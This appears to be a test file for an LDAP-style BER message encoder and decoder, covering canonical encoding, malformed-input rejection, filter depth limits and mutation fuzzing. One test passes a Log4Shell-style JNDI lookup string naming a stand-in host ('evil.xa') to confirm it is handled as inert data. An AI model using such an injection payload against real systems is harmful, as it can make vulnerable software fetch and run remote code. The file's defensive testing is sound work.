@@ -1,0 +1,227 @@
+$lang: 1;
+# directory_wire_basic : BER encoding of directory messages against independent vectors (printed as hex and compared with the expectation file made by a separate encoder), decoding, canonical rules.
+$import: $tk::testkit;
+$import: $nt::directory_services;
+$buf[uint8:1024] mb;
+$buf[uint8:1024] hb;
+$buf[uint8:512] tb;
+$buf[uint8:256] ob;
+$fn:"hexval"(uint8 c) -> uint64 { $if (c >= 97) { $ret c as uint64 - 87; } $if (c >= 65) { $ret c as uint64 - 55; } $ret c as uint64 - 48; }
+# hex text to bytes into hb; returns the length
+$fn:"hx"(&[uint8] t) -> uint64 {
+    $var: uint64 i <- 0;
+    $while (i + 1 < t.len) { hb[i >&s 1] <- (hexval(t[i]) * 16 + hexval(t[i + 1])) as uint8; i += 2; }
+    $ret t.len >&s 1;
+}
+$fn:"show"(str label, &WireWriter w) {
+    tk_label(label); tk_hexbytes(mb[0:w.pos]); tk_nl();
+    $ret;
+}
+$fn:"status_of"(&[uint8] msg) -> int64 {
+    $var: WireMessage m;
+    $ret directory_wire_message_open(msg, &m);
+}
+$fn:"filter_roundtrip"(str f) -> bool {
+    $var: WireWriter w; $var: WireMessage m; $var: WireSearch r; $var: uint64 n <- 0; $var: int64 s <- 0;
+    directory_wire_writer_init(&w, mb[0:1024]);
+    s <- directory_wire_encode_search_request(&w, 1, "dc=x", 2, 0, 0, 0, false, f, "");
+    $if (s != NAMING_OK) { $ret false; }
+    $if (directory_wire_message_open(mb[0:w.pos], &m) != NAMING_OK) { $ret false; }
+    $if (directory_wire_decode_search_request(mb[0:w.pos], &m, &r) != NAMING_OK) { $ret false; }
+    $if (directory_wire_filter_to_text(mb[0:w.pos], r.filter_off, r.filter_len, tb[0:512], &n) != NAMING_OK) { $ret false; }
+    $ret naming_eq(tb[0:n], f);
+}
+$fn:"enc_search"(uint64 scope, &[uint8] f, &[uint8] attrs) -> int64 {
+    $var: WireWriter w2;
+    directory_wire_writer_init(&w2, ob[0:256]);
+    $ret directory_wire_encode_search_request(&w2, 1, "dc=x", scope, 0, 0, 0, false, f, attrs);
+}
+$fn:"main"() -> int64 {
+    $var: WireWriter w; $var: WireMessage m; $var: WireResult res; $var: WireSearch sr; $var: WireEntry en; $var: uint64 a <- 0; $var: uint64 b <- 0; $var: uint64 c <- 0; $var: uint64 d <- 0; $var: uint64 n <- 0; $var: uint64 pos <- 0; $var: uint64 end <- 0;
+    $var: uint64 i <- 0; $var: uint64 k <- 0; $var: uint64 bad <- 0; $var: int64 s <- 0; $var: uint64 op <- 0; $var: uint64 seed <- 12345; $var: uint64 ok_count <- 0; $var: AttributeSet aset; $var: Arr[AttributeRow:8] rows; $var: Arr[uint8:256] store;
+    tk_init();
+    directory_wire_writer_init(&w, mb[0:1024]); directory_wire_encode_bind_request(&w, 1, "cn=admin,dc=example,dc=com", "secret"); show("bind", &w);
+    tk_check("bind_status", directory_wire_writer_status(&w) == NAMING_OK);
+    n <- w.pos;
+    tk_check("bind_decode", directory_wire_message_open(mb[0:n], &m) == NAMING_OK && m.id == 1 && m.op == WIRE_OP_BIND_REQUEST && directory_wire_decode_bind_request(mb[0:n], &m, &a, &b, &c, &d) == NAMING_OK && b == 26 && d == 6 && mb[c] == 's');
+    directory_wire_writer_init(&w, mb[0:1024]);
+    s <- directory_wire_encode_search_request(&w, 2, "dc=example,dc=com", 2, 0, 0, 0, false, "(&(objectClass=person)(|(cn=Babs J*)(sn=Jensen)))", "cn\nsn"); show("search", &w);
+    tk_check("search_status", s == NAMING_OK);
+    n <- w.pos;
+    tk_check("search_decode", directory_wire_message_open(mb[0:n], &m) == NAMING_OK && directory_wire_decode_search_request(mb[0:n], &m, &sr) == NAMING_OK && sr.scope == 2 && sr.base_len == 17 && !sr.types_only);
+    tk_check("search_filter_text", directory_wire_filter_to_text(mb[0:n], sr.filter_off, sr.filter_len, tb[0:512], &k) == NAMING_OK && naming_eq(tb[0:k], "(&(objectClass=person)(|(cn=Babs J*)(sn=Jensen)))"));
+    directory_wire_writer_init(&w, mb[0:1024]);
+    directory_wire_entry_begin(&w, 2, WIRE_OP_SEARCH_ENTRY, "cn=a,dc=x");
+    directory_wire_entry_attribute_begin(&w, "cn"); directory_wire_entry_value(&w, "a"); directory_wire_entry_attribute_end(&w);
+    directory_wire_entry_attribute_begin(&w, "objectClass"); directory_wire_entry_value(&w, "top"); directory_wire_entry_value(&w, "person"); directory_wire_entry_attribute_end(&w);
+    tk_check("entry_finish", directory_wire_entry_finish(&w) == NAMING_OK); show("entry", &w);
+    n <- w.pos;
+    tk_check("entry_decode", directory_wire_message_open(mb[0:n], &m) == NAMING_OK && directory_wire_decode_entry(mb[0:n], &m, &en) == NAMING_OK && en.dn_len == 9);
+    tk_check("entry_walk", directory_wire_entry_next(mb[0:n], &en, &a, &b, &pos, &end) == NAMING_OK && b == 2 && directory_wire_next_value(mb[0:n], &pos, end, &c, &d) == NAMING_OK && d == 1 && directory_wire_next_value(mb[0:n], &pos, end, &c, &d) == NAMING_ERR_END
+        && directory_wire_entry_next(mb[0:n], &en, &a, &b, &pos, &end) == NAMING_OK && b == 11 && directory_wire_next_value(mb[0:n], &pos, end, &c, &d) == NAMING_OK && directory_wire_next_value(mb[0:n], &pos, end, &c, &d) == NAMING_OK && d == 6 && directory_wire_entry_next(mb[0:n], &en, &a, &b, &pos, &end) == NAMING_ERR_END);
+    directory_wire_writer_init(&w, mb[0:1024]); directory_wire_encode_result(&w, 2, WIRE_OP_SEARCH_DONE, 0, "", "", ""); show("done", &w);
+    directory_wire_writer_init(&w, mb[0:1024]); directory_wire_encode_result(&w, 3, WIRE_OP_SEARCH_DONE, WIRE_RESULT_REFERRAL, "", "", "ldap://h.example/dc=x"); show("referral", &w);
+    n <- w.pos;
+    tk_check("referral_decode", directory_wire_message_open(mb[0:n], &m) == NAMING_OK && directory_wire_decode_result(mb[0:n], &m, &res) == NAMING_OK && res.code == 10 && res.referral_len == 23);
+    pos <- res.referral_off; end <- res.referral_off + res.referral_len;
+    tk_check("referral_walk", directory_wire_next_text(mb[0:n], &pos, end, &a, &b) == NAMING_OK && b == 21 && directory_wire_next_text(mb[0:n], &pos, end, &a, &b) == NAMING_ERR_END);
+    directory_wire_writer_init(&w, mb[0:1024]); directory_wire_encode_unbind_request(&w, 4); show("unbind", &w);
+    directory_wire_writer_init(&w, mb[0:1024]); directory_wire_encode_extended_request(&w, 5, directory_wire_start_tls_oid(), ""); show("starttls", &w);
+    n <- w.pos;
+    tk_check("starttls_decode", directory_wire_message_open(mb[0:n], &m) == NAMING_OK && directory_wire_decode_extended_request(mb[0:n], &m, &a, &b, &c, &d) == NAMING_OK && b == 22 && naming_eq(mb[a:a + b], directory_wire_start_tls_oid()));
+    directory_wire_writer_init(&w, mb[0:1024]); directory_wire_encode_delete_request(&w, 6, "cn=a,dc=x"); show("delete", &w);
+    n <- w.pos;
+    tk_check("delete_decode", directory_wire_message_open(mb[0:n], &m) == NAMING_OK && directory_wire_decode_delete_request(mb[0:n], &m, &a, &b) == NAMING_OK && b == 9);
+    directory_wire_writer_init(&w, mb[0:1024]); directory_wire_encode_result(&w, 2147483647, WIRE_OP_SEARCH_DONE, 0, "", "", ""); show("bigid", &w);
+    directory_wire_writer_init(&w, mb[0:1024]); directory_wire_encode_result(&w, 128, WIRE_OP_SEARCH_DONE, 0, "", "", ""); show("id128", &w);
+    n <- 0;
+    $while (n < 200) { tb[n] <- 'x'; n += 1; }
+    directory_wire_writer_init(&w, mb[0:1024]); directory_wire_encode_result(&w, 7, WIRE_OP_SEARCH_DONE, 53, "", tb[0:200], ""); show("longdiag", &w);
+    n <- w.pos;
+    tk_check("long_length_decode", directory_wire_message_open(mb[0:n], &m) == NAMING_OK && directory_wire_decode_result(mb[0:n], &m, &res) == NAMING_OK && res.code == 53 && res.diag_len == 200);
+    directory_wire_writer_init(&w, mb[0:1024]); directory_wire_encode_modify_request(&w, 8, "cn=a,dc=x", 2, "mail", "a@x.example"); show("modify", &w);
+    n <- w.pos;
+    tk_check("modify_decode", directory_wire_message_open(mb[0:n], &m) == NAMING_OK && directory_wire_decode_modify_request(mb[0:n], &m, &a, &b, &op, &c, &d, &pos, &end) == NAMING_OK && op == 2 && d == 4 && end == 11);
+    directory_wire_writer_init(&w, mb[0:1024]); directory_wire_encode_reference(&w, 9, "ldap://h1.example/dc=a\nldap://h2.example/dc=b"); show("ref", &w);
+    n <- w.pos;
+    tk_check("reference_decode", directory_wire_message_open(mb[0:n], &m) == NAMING_OK && directory_wire_decode_reference(mb[0:n], &m, &pos, &end) == NAMING_OK && directory_wire_next_text(mb[0:n], &pos, end, &a, &b) == NAMING_OK && directory_wire_next_text(mb[0:n], &pos, end, &a, &b) == NAMING_OK && directory_wire_next_text(mb[0:n], &pos, end, &a, &b) == NAMING_ERR_END);
+    # filters: single element vectors (the same bytes as the oracle lines filt_*)
+    tk_check("filter_roundtrips", filter_roundtrip("(cn=a)") && filter_roundtrip("(&(a=b)(c=d))") && filter_roundtrip("(|(a=b)(!(c=d)))") && filter_roundtrip("(o=univ*of*mich*gan)") && filter_roundtrip("(cn=*)") && filter_roundtrip("(uid>=12)") && filter_roundtrip("(uid<=12)")
+        && filter_roundtrip("(cn~=x)") && filter_roundtrip("(cn=a\\2ab)") && filter_roundtrip("(cn=\\28x\\29)") && filter_roundtrip("(bin=\\00\\01)") && filter_roundtrip("(cn=*x)") && filter_roundtrip("(cn=x*)") && filter_roundtrip("(cn=*x*)") && filter_roundtrip("(&)") && filter_roundtrip("(cn=\\5c)"));
+    tk_label("filt_not_ge"); directory_wire_writer_init(&w, mb[0:1024]); directory_wire_begin(&w, 162); directory_wire_begin(&w, 165); directory_wire_put_octets(&w, 4, "uid"); directory_wire_put_octets(&w, 4, "12"); directory_wire_end(&w); directory_wire_end(&w); tk_hexbytes(mb[0:w.pos]); tk_nl();
+    pos <- 0;
+    directory_wire_writer_init(&w, mb[0:1024]); tk_check("filter_not_ge_encode", wire_filter_encode(&w, "(!(uid>=12))", &pos, 0) == NAMING_OK); tk_label("filt_not_ge_encoded"); tk_hexbytes(mb[0:w.pos]); tk_nl();
+    pos <- 0;
+    directory_wire_writer_init(&w, mb[0:1024]); wire_filter_encode(&w, "(cn=*)", &pos, 0); tk_label("filt_present"); tk_hexbytes(mb[0:w.pos]); tk_nl();
+    pos <- 0;
+    directory_wire_writer_init(&w, mb[0:1024]); wire_filter_encode(&w, "(o=univ*of*mich*gan)", &pos, 0); tk_label("filt_sub"); tk_hexbytes(mb[0:w.pos]); tk_nl();
+    pos <- 0;
+    directory_wire_writer_init(&w, mb[0:1024]); wire_filter_encode(&w, "(cn~=x\\2ay)", &pos, 0); tk_label("filt_approx"); tk_hexbytes(mb[0:w.pos]); tk_nl();
+    tk_check("filter_extensible_unsupported", enc_search(2, "(cn:=x)", "") == NAMING_ERR_WIRE_UNSUPPORTED);
+    tk_check("filter_syntax_refused", enc_search(2, "cn=x", "") == NAMING_ERR_SYNTAX && enc_search(2, "(cn=x)(sn=y)", "") == NAMING_ERR_SYNTAX && enc_search(2, "(cn=\\zz)", "") == NAMING_ERR_SYNTAX);
+    tk_check("filter_depth_bomb", enc_search(2, "(!(!(!(!(!(!(!(!(!(!(!(!(!(!(!(!(!(a=b)))))))))))))))))", "") == NAMING_ERR_LIMIT);
+    tk_check("filter_payload_inert", enc_search(2, "(cn=${jndi:ldap://evil.xa/x})", "") == NAMING_OK);
+    tk_check("bad_scope", enc_search(3, "(a=b)", "") == NAMING_ERR_SYNTAX);
+    tk_check("bad_attribute_list", enc_search(2, "(a=b)", "c n") == NAMING_ERR_ATTRIBUTE);
+    n <- hx("300c02010165070a010004000400");
+    tk_check("canonical_ok", status_of(hb[0:n]) == NAMING_OK);
+    n <- hx("300c02010165070a01000400040000");
+    tk_check("trailing_byte", status_of(hb[0:n]) == NAMING_ERR_WIRE_MALFORMED);
+    n <- hx("30810c02010165070a010004000400");
+    tk_check("long_form_for_short", status_of(hb[0:n]) == NAMING_ERR_WIRE_MALFORMED);
+    n <- hx("308002010165070a0100040004000000");
+    tk_check("indefinite_length", status_of(hb[0:n]) == NAMING_ERR_WIRE_MALFORMED);
+    n <- hx("3084ffffffff020101");
+    tk_check("huge_length_claim", status_of(hb[0:n]) != NAMING_OK);
+    n <- hx("3085000000000c02010165070a010004000400");
+    tk_check("five_length_octets", status_of(hb[0:n]) == NAMING_ERR_WIRE_MALFORMED);
+    n <- hx("3082000c02010165070a010004000400");
+    tk_check("length_leading_zero", status_of(hb[0:n]) == NAMING_ERR_WIRE_MALFORMED);
+    n <- hx("1f0c02010165070a010004000400");
+    tk_check("high_tag_form", status_of(hb[0:n]) == NAMING_ERR_WIRE_MALFORMED);
+    n <- hx("300d0202000165070a010004000400");
+    tk_check("redundant_integer_octet", status_of(hb[0:n]) == NAMING_ERR_WIRE_MALFORMED);
+    n <- hx("300c0201ff65070a010004000400");
+    tk_check("negative_id", status_of(hb[0:n]) == NAMING_ERR_WIRE_MALFORMED);
+    n <- hx("30100205008000000065070a010004000400");
+    tk_check("id_too_large", status_of(hb[0:n]) == NAMING_ERR_WIRE_MALFORMED);
+    n <- hx("300c02010141070a010004000400");
+    tk_check("unknown_op_tag", status_of(hb[0:n]) == NAMING_ERR_WIRE_UNSUPPORTED);
+    n <- hx("300c020101650a0a010004000400");
+    tk_check("inner_length_exceeds", status_of(hb[0:n]) == NAMING_ERR_WIRE_MALFORMED);
+    n <- hx("310c02010165070a010004000400");
+    tk_check("not_a_set", status_of(hb[0:n]) == NAMING_ERR_WIRE_MALFORMED);
+    n <- hx("30");
+    tk_check("one_byte", status_of(hb[0:n]) == NAMING_ERR_WIRE_MALFORMED);
+    n <- hx("300c02010165070a010104000400");
+    tk_check("result_code_one", directory_wire_message_open(hb[0:n], &m) == NAMING_OK && directory_wire_decode_result(hb[0:n], &m, &res) == NAMING_OK && res.code == 1);
+    n <- hx("300d02010165070a01000400040001");
+    tk_check("result_short_body", directory_wire_message_open(hb[0:n], &m) != NAMING_OK || directory_wire_decode_result(hb[0:n], &m, &res) != NAMING_OK);
+    n <- hx("3020020101631b040464633d780a01020a01000201000201000101018702636e3000");
+    tk_check("boolean_not_canonical", directory_wire_message_open(hb[0:n], &m) == NAMING_OK && directory_wire_decode_search_request(hb[0:n], &m, &sr) == NAMING_ERR_WIRE_MALFORMED);
+    n <- hx("3020020101631b040464633d780a01020a01000201000201000101008702636e3000");
+    tk_check("search_decode_ok", directory_wire_message_open(hb[0:n], &m) == NAMING_OK && directory_wire_decode_search_request(hb[0:n], &m, &sr) == NAMING_OK);
+    n <- hx("3020020101631b040464633d780a01030a01000201000201000101008702636e3000");
+    tk_check("scope_three", directory_wire_message_open(hb[0:n], &m) == NAMING_OK && directory_wire_decode_search_request(hb[0:n], &m, &sr) == NAMING_ERR_WIRE_MALFORMED);
+    n <- hx("3020020101631b040464633d780a01020a01000201ff0201000101008702636e3000");
+    tk_check("negative_size_limit", directory_wire_message_open(hb[0:n], &m) == NAMING_OK && directory_wire_decode_search_request(hb[0:n], &m, &sr) == NAMING_ERR_WIRE_MALFORMED);
+    n <- hx("3021020101631c040564633d0a780a01020a01000201000201000101008702636e3000");
+    tk_check("lf_in_base", directory_wire_message_open(hb[0:n], &m) == NAMING_OK && directory_wire_decode_search_request(hb[0:n], &m, &sr) == NAMING_ERR_INVALID_TEXT);
+    n <- hx("3022020101631d040664633dc0af780a01020a01000201000201000101008702636e3000");
+    tk_check("overlong_utf8_in_base", directory_wire_message_open(hb[0:n], &m) == NAMING_OK && directory_wire_decode_search_request(hb[0:n], &m, &sr) == NAMING_ERR_INVALID_TEXT);
+    n <- hx("301a02010165070a010004000400a00c300a0405312e322e330101ff");
+    tk_check("critical_control", status_of(hb[0:n]) == NAMING_ERR_WIRE_UNSUPPORTED);
+    n <- hx("301702010165070a010004000400a00930070405312e322e33");
+    tk_check("noncritical_control", status_of(hb[0:n]) == NAMING_OK);
+    n <- hx("301a02010165070a010004000400a00c300a0405312e322e33010101");
+    tk_check("control_boolean_not_canonical", status_of(hb[0:n]) == NAMING_ERR_WIRE_MALFORMED);
+    n <- hx("300c020101600702010204008000");
+    tk_check("bind_version_two", directory_wire_message_open(hb[0:n], &m) == NAMING_OK && directory_wire_decode_bind_request(hb[0:n], &m, &a, &b, &c, &d) == NAMING_ERR_WIRE_UNSUPPORTED);
+    n <- hx("3013020101600e0201030400a3070405504c41494e");
+    tk_check("bind_sasl_refused", directory_wire_message_open(hb[0:n], &m) == NAMING_OK && directory_wire_decode_bind_request(hb[0:n], &m, &a, &b, &c, &d) == NAMING_ERR_WIRE_UNSUPPORTED);
+    n <- hx("300e02010165090a010a04000400a300");
+    tk_check("empty_referral_list", directory_wire_message_open(hb[0:n], &m) == NAMING_OK && directory_wire_decode_result(hb[0:n], &m, &res) == NAMING_ERR_WIRE_MALFORMED);
+    n <- hx("301a02010165150a010a04000400a30c040a6c6461703a2f2f682f01");
+    tk_check("control_char_in_referral", directory_wire_message_open(hb[0:n], &m) == NAMING_OK && directory_wire_decode_result(hb[0:n], &m, &res) == NAMING_ERR_INVALID_TEXT);
+    n <- hx("30290201016324040464633d780a01020a0100020100020100010100a40b04016f30068101788001793000");
+    tk_check("substring_initial_in_middle", directory_wire_message_open(hb[0:n], &m) == NAMING_OK && directory_wire_decode_search_request(hb[0:n], &m, &sr) == NAMING_OK && directory_wire_filter_to_text(hb[0:n], sr.filter_off, sr.filter_len, tb[0:512], &k) == NAMING_ERR_WIRE_MALFORMED);
+    n <- hx("3021020101631c040464633d780a01020a0100020100020100010100a9038101783000");
+    tk_check("extensible_filter_unsupported", directory_wire_message_open(hb[0:n], &m) == NAMING_OK && directory_wire_decode_search_request(hb[0:n], &m, &sr) == NAMING_OK && directory_wire_filter_to_text(hb[0:n], sr.filter_off, sr.filter_len, tb[0:512], &k) == NAMING_ERR_WIRE_UNSUPPORTED);
+    n <- hx("3030020101632b040464633d780a01020a0100020100020100010100a3120402636e040c6129287569643d2a29007fff3000");
+    tk_check("hostile_value_escaped_in_text", directory_wire_message_open(hb[0:n], &m) == NAMING_OK && directory_wire_decode_search_request(hb[0:n], &m, &sr) == NAMING_OK && directory_wire_filter_to_text(hb[0:n], sr.filter_off, sr.filter_len, tb[0:512], &k) == NAMING_OK && naming_eq(tb[0:k], "(cn=a\\29\\28uid=\\2a\\29\\00\\7f\\ff)") && filter_check(tb[0:k]) == NAMING_OK);
+    n <- hx("3074020101636f040464633d780a01020a0100020100020100010100a256a254a252a250a24ea24ca24aa248a246a244a242a240a23ea23ca23aa238a236a234a232a230a22ea22ca22aa228a226a224a222a220a21ea21ca21aa218a216a214a212a210a20ea20ca20aa208a3060401610401623000");
+    tk_check("ber_filter_depth_bomb", directory_wire_message_open(hb[0:n], &m) == NAMING_OK && directory_wire_decode_search_request(hb[0:n], &m, &sr) == NAMING_OK && directory_wire_filter_to_text(hb[0:n], sr.filter_off, sr.filter_len, tb[0:512], &k) == NAMING_ERR_LIMIT);
+
+    # truncation at every length and a deterministic byte flip run over the bind and search messages never crash and never succeed on a truncation
+    directory_wire_writer_init(&w, mb[0:1024]); directory_wire_encode_bind_request(&w, 1, "cn=admin,dc=example,dc=com", "secret");
+    n <- w.pos; i <- 0; bad <- 0;
+    $while (i < n) { $if (directory_wire_message_open(mb[0:i], &m) == NAMING_OK) { bad += 1; } i += 1; }
+    tk_check("bind_truncations_all_refused", bad == 0);
+    i <- 0; ok_count <- 0;
+    $while (i < 3000) {
+        k <- 0;
+        $while (k < n) { hb[k] <- mb[k]; k += 1; }
+        seed <- (seed * 6364136223846793005 + 1442695040888963407);
+        hb[(seed >&s 33) % n] <- ((seed >&s 17) & 255) as uint8;
+        $if (directory_wire_message_open(hb[0:n], &m) == NAMING_OK) {
+            ok_count += 1;
+            directory_wire_decode_bind_request(hb[0:n], &m, &a, &b, &c, &d);
+            directory_wire_decode_result(hb[0:n], &m, &res);
+            directory_wire_decode_search_request(hb[0:n], &m, &sr);
+        }
+        i += 1;
+    }
+    tk_check("bind_mutations_survive", ok_count < 3000);
+    directory_wire_writer_init(&w, mb[0:1024]);
+    directory_wire_encode_search_request(&w, 2, "dc=example,dc=com", 2, 0, 0, 0, false, "(&(objectClass=person)(|(cn=Babs J*)(sn=Jensen)))", "cn\nsn");
+    n <- w.pos; i <- 0; ok_count <- 0; bad <- 0;
+    $while (i < 4000) {
+        k <- 0;
+        $while (k < n) { hb[k] <- mb[k]; k += 1; }
+        seed <- (seed * 6364136223846793005 + 1442695040888963407);
+        hb[(seed >&s 33) % n] <- ((seed >&s 17) & 255) as uint8;
+        $if (directory_wire_message_open(hb[0:n], &m) == NAMING_OK) {
+            ok_count += 1;
+            $if (directory_wire_decode_search_request(hb[0:n], &m, &sr) == NAMING_OK) {
+                s <- directory_wire_filter_to_text(hb[0:n], sr.filter_off, sr.filter_len, tb[0:512], &k);
+                $if (s == NAMING_OK && filter_check(tb[0:k]) != NAMING_OK && naming_text_valid(tb[0:k])) { bad += 1; }
+            }
+        }
+        i += 1;
+    }
+    tk_check("search_mutations_decoded_filters_are_valid_text", bad == 0);
+    # an attribute set to a wire entry and back
+    attribute_set_init(&aset, rows[0:8], store[0:256]);
+    attribute_set_put(&aset, 3, "cn", "a"); attribute_set_put(&aset, 3, "mail", "x"); attribute_set_put(&aset, 3, "cn", "b"); attribute_set_put(&aset, 4, "cn", "other");
+    directory_wire_writer_init(&w, mb[0:1024]);
+    tk_check("entry_from_set", directory_wire_encode_entry_from_set(&w, 9, WIRE_OP_SEARCH_ENTRY, "cn=a,dc=x", &aset, 3) == NAMING_OK);
+    n <- w.pos; pos <- 0;
+    tk_check("entry_from_set_decode", directory_wire_message_open(mb[0:n], &m) == NAMING_OK && directory_wire_decode_entry(mb[0:n], &m, &en) == NAMING_OK && directory_wire_entry_next(mb[0:n], &en, &a, &b, &pos, &end) == NAMING_OK && b == 2
+        && directory_wire_next_value(mb[0:n], &pos, end, &c, &d) == NAMING_OK && directory_wire_next_value(mb[0:n], &pos, end, &c, &d) == NAMING_OK && directory_wire_next_value(mb[0:n], &pos, end, &c, &d) == NAMING_ERR_END
+        && directory_wire_entry_next(mb[0:n], &en, &a, &b, &pos, &end) == NAMING_OK && b == 4 && directory_wire_entry_next(mb[0:n], &en, &a, &b, &pos, &end) == NAMING_ERR_END);
+    # writer bounds: a small buffer fails with a status, never writes outside
+    directory_wire_writer_init(&w, ob[0:10]);
+    directory_wire_encode_bind_request(&w, 1, "cn=admin,dc=example,dc=com", "secret");
+    tk_check("writer_full", directory_wire_writer_status(&w) == NAMING_ERR_FULL);
+    $ret tk_finish();
+}
